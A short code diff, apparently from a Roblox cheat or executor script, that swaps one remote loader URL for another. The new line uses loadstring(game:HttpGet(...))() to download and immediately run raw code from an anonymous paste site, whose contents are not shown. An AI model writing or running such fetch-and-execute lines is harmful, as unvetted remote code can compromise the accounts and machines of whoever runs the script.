@@ -163,7 +163,7 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/248f793a6671c9b72ee182c1a94d24cc.lua"))()
+    loadstring(game:HttpGet("https://pastefy.app/eDmA1TWp/raw"))()
 
     task.wait(1)
 
